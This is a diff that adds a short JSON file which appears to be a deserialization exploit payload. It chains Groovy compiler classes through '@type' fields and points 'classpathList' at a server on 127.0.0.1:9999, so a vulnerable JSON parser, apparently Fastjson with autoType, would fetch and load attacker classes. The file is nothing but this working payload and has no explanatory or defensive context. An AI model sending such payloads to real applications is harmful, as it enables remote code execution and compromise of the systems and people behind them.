@@ -1,0 +1,8 @@
+{
+  "@type": "org.codehaus.groovy.control.ProcessingUnit",
+  "@type": "org.codehaus.groovy.tools.javac.JavaStubCompilationUnit",
+  "config": {
+    "@type": "org.codehaus.groovy.control.CompilerConfiguration",
+    "classpathList": "http://127.0.0.1:9999/"
+  }
+}
